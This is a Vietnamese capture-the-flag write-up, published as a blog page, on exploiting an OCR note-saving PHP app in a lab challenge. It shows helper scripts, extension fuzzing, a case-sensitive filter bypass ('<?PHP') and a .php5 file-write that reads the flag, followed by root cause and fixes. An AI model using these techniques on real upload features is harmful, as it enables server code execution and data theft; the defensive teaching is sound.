@@ -1,0 +1,331 @@
+<!doctype html>
+<html lang="vi">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <meta name="theme-color" content="#090b0b">
+  <title>OCR Note Saver | Hoang Ngoc Lam</title>
+  <meta name="description" content="Phân tích luồng OCR, fuzz extension cũ, bypass bộ lọc nội dung và biến tính năng lưu note thành ghi file thực thi phía server.">
+  <link rel="stylesheet" href="../../../static/css/writeup.css">
+</head>
+<body>
+  <div class="noise" aria-hidden="true"></div>
+  <header class="article-header">
+    <a class="brand" href="../../../">HL<span>//</span>SEC</a>
+    <a class="back-link" href="../../../#writeups">← Tất cả writeup</a>
+  </header>
+  <main>
+    <section class="article-hero">
+      <div class="article-kicker"><span>LYKN CTF 2026</span><span>Web</span></div>
+      <h1>OCR Note Saver</h1>
+      <p class="article-summary">Phân tích luồng OCR, fuzz extension cũ, bypass bộ lọc nội dung và biến tính năng lưu note thành ghi file thực thi phía server.</p>
+      <div class="article-meta">
+        <span>2026-07-19</span>
+        <span>15 phút</span>
+        <span>425 điểm</span>
+        <span>Hoàn tất</span>
+      </div>
+      <div class="skill-tags"><span>File write</span><span>Extension bypass</span><span>OCR</span><span>PHP</span><span>RCE</span></div>
+    </section>
+    
+    <div class="article-layout">
+      <article class="writeup-body"><blockquote>
+<p>Mục tiêu bài viết: trình bày lại quá trình phân tích một thử thách Web CTF theo hướng phù hợp để đưa lên blog/portfolio xin intern pentest. Nội dung chỉ áp dụng trong môi trường CTF được cấp quyền.</p>
+</blockquote>
+<h2 id="1-thong-tin-thu-thach">1. Thông tin thử thách</h2>
+<ul>
+<li><strong>Tên challenge:</strong> OCR</li>
+<li><strong>Category:</strong> Web</li>
+<li><strong>Điểm:</strong> 425</li>
+<li><strong>Mô tả:</strong> <code>An exposed OCR note saver. Draw, recognize, save — and see what a note can become.</code></li>
+<li><strong>Ứng dụng:</strong> OCR Note Saver, một app cho phép vẽ chữ trên canvas, OCR thành text, rồi lưu thành note phía server.</li>
+</ul>
+<p><img src="../../../static/img/lyknctf/ocr/images/01-challenge-card.png" alt="Challenge card"></p>
+<p>Khi truy cập instance, giao diện cho thấy app có 3 bước chính: vẽ text, nhận diện bằng Tesseract, sau đó lưu note trên server.</p>
+<p><img src="../../../static/img/lyknctf/ocr/images/02-ocr-note-saver-home.png" alt="OCR Note Saver home"></p>
+<p>Release notes là hint rất quan trọng:</p>
+<pre><code class="language-text">Hardening update: executable note extensions are blocked,
+unsafe-looking tokens are rejected, and stale notes are cleaned automatically.
+
+- Max OCR result size: 2048 chars
+- Saved notes expire automatically
+- Legacy note compatibility enabled
+</code></pre>
+<p>Từ mô tả này có thể suy luận ban đầu:</p>
+<ul>
+<li>App có chức năng ghi file server-side.</li>
+<li>Có cơ chế chặn extension thực thi, nhưng có thể là blacklist chưa đầy đủ.</li>
+<li>Có filter nội dung OCR, nhưng có thể bypass được.</li>
+<li>Từ khóa “legacy note compatibility” gợi ý có hành vi cũ hoặc extension cũ vẫn được hỗ trợ.</li>
+</ul>
+<h2 id="2-recon-ban-dau">2. Recon ban đầu</h2>
+<p>Kiểm tra HTTP header:</p>
+<pre><code class="language-bash">curl -i &quot;$BASE/&quot;
+</code></pre>
+<p>Điểm đáng chú ý:</p>
+<pre><code class="language-http">X-Powered-By: PHP/8.2.32
+Set-Cookie: PHPSESSID=...
+</code></pre>
+<p><img src="../../../static/img/lyknctf/ocr/images/03-php-session-cookie.png" alt="PHP session cookie"></p>
+<p>Điều này cho biết backend chạy PHP. Nếu ứng dụng cho ghi file vào thư mục public, ta cần kiểm tra liệu file có thể được server xử lý như PHP hay không.</p>
+<h2 id="3-phan-tich-luong-hoat-dong-cua-app">3. Phân tích luồng hoạt động của app</h2>
+<p>HTML phía client cho thấy form OCR gửi một field <code>image_data</code> lên <code>/</code>:</p>
+<pre><code class="language-html">&lt;form id=&quot;ocrForm&quot; method=&quot;post&quot; hidden&gt;
+  &lt;input type=&quot;hidden&quot; name=&quot;image_data&quot; id=&quot;image_data&quot;&gt;
+&lt;/form&gt;
+</code></pre>
+<p>JavaScript lấy canvas chuyển thành base64 PNG rồi submit:</p>
+<pre><code class="language-js">function sendCanvas() {
+  document.getElementById(&#39;image_data&#39;).value = c.toDataURL(&#39;image/png&#39;);
+  document.getElementById(&#39;ocrForm&#39;).submit();
+}
+</code></pre>
+<p>Sau khi OCR thành công, server trả về form save:</p>
+<pre><code class="language-html">&lt;input type=&quot;hidden&quot; name=&quot;save_output&quot; value=&quot;1&quot;&gt;
+&lt;input type=&quot;hidden&quot; name=&quot;ocr_id&quot; value=&quot;...&quot;&gt;
+&lt;input id=&quot;filename&quot; name=&quot;filename&quot; value=&quot;note.txt&quot;&gt;
+</code></pre>
+<p>Vậy flow thật sự là:</p>
+<pre><code class="language-text">image_data -&gt; OCR -&gt; ocr_id -&gt; save_output + ocr_id + filename -&gt; saved/&lt;filename&gt;
+</code></pre>
+<p><img src="../../../static/img/lyknctf/ocr/images/04-attack-flow.svg" alt="Attack flow"></p>
+<h2 id="4-tao-anh-ocr-bang-script">4. Tạo ảnh OCR bằng script</h2>
+<p>Do app chỉ nhận ảnh PNG từ canvas, mình tạo helper bằng Python/Pillow để sinh ảnh chứa text cần OCR:</p>
+<pre><code class="language-python">from PIL import Image, ImageDraw, ImageFont
+import base64, io, sys
+
+text = sys.argv[1]
+font = ImageFont.truetype(&#39;/usr/share/fonts/truetype/dejavu/DejaVuSansMono-Bold.ttf&#39;, 46)
+W = max(1700, len(text) * 42 + 180)
+H = 230
+
+img = Image.new(&#39;RGB&#39;, (W, H), &#39;white&#39;)
+draw = ImageDraw.Draw(img)
+draw.text((60, 75), text, fill=&#39;black&#39;, font=font)
+
+buf = io.BytesIO()
+img.save(buf, format=&#39;PNG&#39;)
+print(&#39;data:image/png;base64,&#39; + base64.b64encode(buf.getvalue()).decode())
+</code></pre>
+<p>Helper submit OCR + save:</p>
+<pre><code class="language-bash">ocr_save2 () {
+  local text=&quot;$1&quot;
+  local fname=&quot;$2&quot;
+  local safe=$(echo &quot;$fname&quot; | tr -c &#39;A-Za-z0-9&#39; &#39;_&#39;)
+
+  DATA=$(python3 make_img2.py &quot;$text&quot;)
+
+  curl -s -i -b cookie.txt -c cookie.txt \
+    -X POST &quot;$BASE/&quot; \
+    --data-urlencode &quot;image_data=$DATA&quot; \
+    | tee &quot;ocr2_$safe.html&quot; &gt;/dev/null
+
+  ID=$(grep -oP &#39;name=&quot;ocr_id&quot; value=&quot;\K[^&quot;]+&#39; &quot;ocr2_$safe.html&quot; | head -1)
+
+  curl -s -i -b cookie.txt -c cookie.txt \
+    -X POST &quot;$BASE/&quot; \
+    --data-urlencode &quot;save_output=1&quot; \
+    --data-urlencode &quot;ocr_id=$ID&quot; \
+    --data-urlencode &quot;filename=$fname&quot; \
+    | tee &quot;save2_$safe.html&quot; &gt;/dev/null
+
+  grep -nEi &quot;saved|error|invalid|blocked|unsafe&quot; &quot;save2_$safe.html&quot;
+}
+</code></pre>
+<h2 id="5-kiem-tra-file-saved-co-public-khong">5. Kiểm tra file saved có public không</h2>
+<p>Tạo note bình thường:</p>
+<pre><code class="language-bash">ocr_save2 &quot;HELLO123&quot; &quot;test.txt&quot;
+curl -i &quot;$BASE/saved/test.txt&quot;
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-http">HTTP/1.1 200 OK
+Content-Type: text/plain; charset=UTF-8
+
+HELLO123
+</code></pre>
+<p>Kết luận: thư mục <code>/saved/</code> có thể truy cập trực tiếp từ web.</p>
+<h2 id="6-fuzz-filename-va-extension">6. Fuzz filename và extension</h2>
+<p>Test các extension thường gặp:</p>
+<pre><code class="language-bash">for ext in php php3 php4 php5 php7 pht phtml phar shtml cgi pl txt md log inc; do
+  echo &quot;===== $ext =====&quot;
+  ocr_save2 &quot;HELLO123&quot; &quot;a.$ext&quot; | grep -Ei &quot;Saved as|Executable|Invalid|unsafe|error&quot;
+done
+</code></pre>
+<p>Kết quả quan trọng:</p>
+<pre><code class="language-text">.php    -&gt; Executable note extensions are not allowed
+.phtml  -&gt; Executable note extensions are not allowed
+.phar   -&gt; Executable note extensions are not allowed
+.cgi    -&gt; Executable note extensions are not allowed
+.pl     -&gt; Executable note extensions are not allowed
+.inc    -&gt; Executable note extensions are not allowed
+
+.php3   -&gt; Saved
+.php4   -&gt; Saved
+.php5   -&gt; Saved
+.php7   -&gt; Saved
+.pht    -&gt; Saved
+.shtml  -&gt; Saved
+.txt    -&gt; Saved
+.md     -&gt; Saved
+.log    -&gt; Saved
+</code></pre>
+<p>Tiếp tục kiểm tra response khi truy cập từng file:</p>
+<pre><code class="language-bash">curl -i &quot;$BASE/saved/a.php3&quot;
+curl -i &quot;$BASE/saved/a.php4&quot;
+curl -i &quot;$BASE/saved/a.php5&quot;
+curl -i &quot;$BASE/saved/a.php7&quot;
+</code></pre>
+<p>Điểm mấu chốt:</p>
+<pre><code class="language-http">GET /saved/a.php5
+X-Powered-By: PHP/8.2.32
+Content-Type: text/html; charset=UTF-8
+</code></pre>
+<p>Trong khi các extension khác đa số bị trả về <code>text/plain</code>. Điều này cho thấy <code>.php5</code> được PHP engine xử lý.</p>
+<h2 id="7-bypass-filter-noi-dung">7. Bypass filter nội dung</h2>
+<p>Thử payload PHP thông thường:</p>
+<pre><code class="language-bash">ocr_save2 &quot;&lt;?php echo 12345; ?&gt;&quot; &quot;poc.txt&quot;
+</code></pre>
+<p>Server báo:</p>
+<pre><code class="language-text">The recognized text looks unsafe and was not saved.
+</code></pre>
+<p>Tiếp tục thử các biến thể:</p>
+<pre><code class="language-bash">ocr_save2 &#39;&lt;? echo 12345; ?&gt;&#39; &#39;b4.php5&#39;
+curl -i &quot;$BASE/saved/b4.php5&quot;
+</code></pre>
+<p>Kết quả trả về:</p>
+<pre><code class="language-text">12345
+</code></pre>
+<p>Sau đó phát hiện biến thể viết hoa cũng chạy:</p>
+<pre><code class="language-bash">ocr_save2 &quot;&lt;?PHP echo 12345;?&gt;&quot; &quot;probe.php5&quot;
+curl -i &quot;$BASE/saved/probe.php5&quot;
+</code></pre>
+<p>Filter chặn <code>&lt;?php</code> thường hoặc <code>&lt;?=</code>, nhưng không chặn <code>&lt;?PHP</code> viết hoa. Đây là lỗi do kiểm tra blacklist phân biệt hoa/thường.</p>
+<h2 id="8-van-de-ocr-doc-sai-payload">8. Vấn đề OCR đọc sai payload</h2>
+<p>Khi payload dài, OCR có thể đọc sai. Ví dụ payload:</p>
+<pre><code class="language-php">&lt;?PHP readfile(&#39;/flag&#39;);
+</code></pre>
+<p>bị OCR nhận thành:</p>
+<pre><code class="language-php">&lt;?PHP readfile(&#39;/flac
+</code></pre>
+<p>Điều này gây parse error. Cách xử lý là:</p>
+<ul>
+<li>Dùng font monospace, canvas rộng hơn.</li>
+<li>Dùng payload ngắn nhất có thể.</li>
+<li>Lưu thử vào <code>.txt</code> trước để kiểm tra OCR đọc đúng rồi mới lưu vào <code>.php5</code>.</li>
+</ul>
+<p>Payload ngắn và ổn định hơn:</p>
+<pre><code class="language-php">&lt;?PHP include&#39;/flag&#39; ;?&gt;
+</code></pre>
+<p>Kiểm tra OCR trước:</p>
+<pre><code class="language-bash">PAY=&quot;&lt;?PHP include&#39;/flag&#39;;?&gt;&quot;
+ocr_save2 &quot;$PAY&quot; &quot;check.txt&quot;
+curl &quot;$BASE/saved/check.txt&quot;
+</code></pre>
+<p>OCR nhận ra gần đúng và PHP vẫn hợp lệ:</p>
+<pre><code class="language-php">&lt;?PHP include&#39;/flag&#39; ;?&gt;
+</code></pre>
+<h2 id="9-khai-thac-cuoi-cung">9. Khai thác cuối cùng</h2>
+<p>Lưu payload vào <code>.php5</code>:</p>
+<pre><code class="language-bash">PAY=&quot;&lt;?PHP include&#39;/flag&#39;;?&gt;&quot;
+ocr_save2 &quot;$PAY&quot; &quot;flag.php5&quot;
+curl -i &quot;$BASE/saved/flag.php5&quot;
+</code></pre>
+<p>Kết quả:</p>
+<pre><code class="language-text">LYKNCTF{f90deb2f56e3452ca98f8ebcd8125576}
+</code></pre>
+<h2 id="10-root-cause">10. Root cause</h2>
+<p>Lỗ hổng không đến từ OCR trực tiếp, mà đến từ việc kết quả OCR được lưu thành file trong thư mục public.</p>
+<p>Các lỗi chính:</p>
+<ol>
+<li><strong>User-controlled filename</strong>: người dùng kiểm soát tên file lưu trên server.</li>
+<li><strong>Public writable directory</strong>: file được lưu vào <code>/saved/</code> và truy cập trực tiếp qua web.</li>
+<li><strong>Blacklist extension không đầy đủ</strong>: <code>.php</code> bị chặn nhưng <code>.php5</code> vẫn được phép.</li>
+<li><strong>PHP handler vẫn xử lý <code>.php5</code></strong>: Apache/PHP được cấu hình để execute file <code>.php5</code>.</li>
+<li><strong>Content filter phân biệt hoa/thường</strong>: chặn <code>&lt;?php</code> nhưng không chặn <code>&lt;?PHP</code>.</li>
+<li><strong>Không tách biệt upload directory khỏi execution</strong>: thư mục lưu note vẫn có khả năng thực thi code.</li>
+</ol>
+<h2 id="11-cach-va-loi">11. Cách vá lỗi</h2>
+<p>Một số hướng phòng thủ đúng hơn:</p>
+<ul>
+<li>Không bao giờ cho thư mục upload/note có quyền execute script.</li>
+<li>Cấu hình web server để <code>/saved/</code> chỉ serve static text, không chạy PHP.</li>
+<li>Dùng allowlist extension thay vì blacklist, ví dụ chỉ cho <code>.txt</code>, <code>.md</code>, <code>.log</code>.</li>
+<li>Đổi tên file server-side, không dùng trực tiếp filename từ user.</li>
+<li>Lưu nội dung vào database hoặc object storage thay vì webroot.</li>
+<li>Nếu bắt buộc lưu file, đặt ngoài document root.</li>
+<li>Content filter không nên là lớp bảo vệ chính; lỗi cấu hình execution mới là nguyên nhân nguy hiểm nhất.</li>
+</ul>
+<p>Ví dụ cấu hình Apache an toàn hơn cho thư mục upload:</p>
+<pre><code class="language-apache">&lt;Directory /var/www/html/saved&gt;
+    php_admin_flag engine off
+    Options -ExecCGI
+    RemoveHandler .php .php3 .php4 .php5 .phtml .phar
+&lt;/Directory&gt;
+</code></pre>
+<h2 id="12-bai-hoc-pentest-rut-ra">12. Bài học pentest rút ra</h2>
+<p>Khi gặp một chức năng “save file” trong web app, nên kiểm tra theo thứ tự:</p>
+<pre><code class="language-text">1. File được lưu ở đâu?
+2. Có truy cập trực tiếp qua URL được không?
+3. Filename có do user kiểm soát không?
+4. Extension nào được phép?
+5. Web server xử lý extension đó như static hay executable?
+6. Có content filter không?
+7. Filter có phân biệt hoa/thường không?
+8. Có legacy extension hoặc legacy compatibility không?
+</code></pre>
+<p>Trong bài này, hint “executable note extensions are blocked” không có nghĩa là an toàn. Nó là dấu hiệu để test xem <strong>chặn bằng blacklist hay allowlist</strong>. Khi blacklist thiếu <code>.php5</code>, kết hợp với PHP handler, ta biến note bình thường thành file PHP thực thi được.</p>
+<h2 id="13-timeline-lenh-chinh">13. Timeline lệnh chính</h2>
+<pre><code class="language-bash"># 1. Tạo note thường
+ocr_save2 &quot;HELLO123&quot; &quot;test.txt&quot;
+curl -i &quot;$BASE/saved/test.txt&quot;
+
+# 2. Fuzz extension
+for ext in php php3 php4 php5 php7 pht phtml phar shtml cgi pl txt md log inc; do
+  ocr_save2 &quot;HELLO123&quot; &quot;a.$ext&quot;
+done
+
+# 3. Xác nhận .php5 được PHP xử lý
+curl -i &quot;$BASE/saved/a.php5&quot;
+
+# 4. Test PHP execution
+ocr_save2 &quot;&lt;?PHP echo 12345;?&gt;&quot; &quot;probe.php5&quot;
+curl -i &quot;$BASE/saved/probe.php5&quot;
+
+# 5. Kiểm tra OCR payload đọc flag
+PAY=&quot;&lt;?PHP include&#39;/flag&#39;;?&gt;&quot;
+ocr_save2 &quot;$PAY&quot; &quot;check.txt&quot;
+curl &quot;$BASE/saved/check.txt&quot;
+
+# 6. Lấy flag
+ocr_save2 &quot;$PAY&quot; &quot;flag.php5&quot;
+curl -i &quot;$BASE/saved/flag.php5&quot;
+</code></pre>
+<h2 id="14-ket-luan">14. Kết luận</h2>
+<p>Đây là một challenge web rất hay vì nó không yêu cầu kỹ thuật quá phức tạp, nhưng buộc người làm phải đi đúng tư duy pentest:</p>
+<ul>
+<li>Hiểu chức năng trước khi exploit.</li>
+<li>Không đoán payload ngay từ đầu.</li>
+<li>Kiểm chứng từng giả thuyết bằng curl.</li>
+<li>Fuzz filter theo hướng có mục tiêu.</li>
+<li>Tận dụng hint trong UI để suy luận root cause.</li>
+</ul>
+<p>Khai thác cuối cùng là kết quả của chuỗi lỗi nhỏ: ghi file public + extension blacklist thiếu + PHP legacy extension + content filter case-sensitive.</p>
+</article>
+      <nav class="article-toc" aria-label="Mục lục">
+    <p class="toc-eyebrow">Mục lục bài viết</p>
+    <ol>
+      <li class="toc-level-2"><a href="#1-thong-tin-thu-thach">1. Thông tin thử thách</a></li><li class="toc-level-2"><a href="#2-recon-ban-dau">2. Recon ban đầu</a></li><li class="toc-level-2"><a href="#3-phan-tich-luong-hoat-dong-cua-app">3. Phân tích luồng hoạt động của app</a></li><li class="toc-level-2"><a href="#4-tao-anh-ocr-bang-script">4. Tạo ảnh OCR bằng script</a></li><li class="toc-level-2"><a href="#5-kiem-tra-file-saved-co-public-khong">5. Kiểm tra file saved có public không</a></li><li class="toc-level-2"><a href="#6-fuzz-filename-va-extension">6. Fuzz filename và extension</a></li><li class="toc-level-2"><a href="#7-bypass-filter-noi-dung">7. Bypass filter nội dung</a></li><li class="toc-level-2"><a href="#8-van-de-ocr-doc-sai-payload">8. Vấn đề OCR đọc sai payload</a></li><li class="toc-level-2"><a href="#9-khai-thac-cuoi-cung">9. Khai thác cuối cùng</a></li><li class="toc-level-2"><a href="#10-root-cause">10. Root cause</a></li><li class="toc-level-2"><a href="#11-cach-va-loi">11. Cách vá lỗi</a></li><li class="toc-level-2"><a href="#12-bai-hoc-pentest-rut-ra">12. Bài học pentest rút ra</a></li><li class="toc-level-2"><a href="#13-timeline-lenh-chinh">13. Timeline lệnh chính</a></li><li class="toc-level-2"><a href="#14-ket-luan">14. Kết luận</a></li>
+    </ol>
+  </nav>
+    </div>
+    <aside class="scope-note">
+      <strong>Phạm vi đạo đức.</strong>
+      Nội dung mô tả kỹ thuật trong môi trường CTF/lab được cấp quyền. Không áp dụng lên hệ thống thực khi chưa có sự cho phép rõ ràng.
+    </aside>
+  </main>
+  <footer>
+    <p>Hoang Ngoc Lam · Web Application Security · Offensive Security</p>
+    <a href="mailto:lamnhoang7805@gmail.com">lamnhoang7805@gmail.com</a>
+  </footer>
+</body>
+</html>
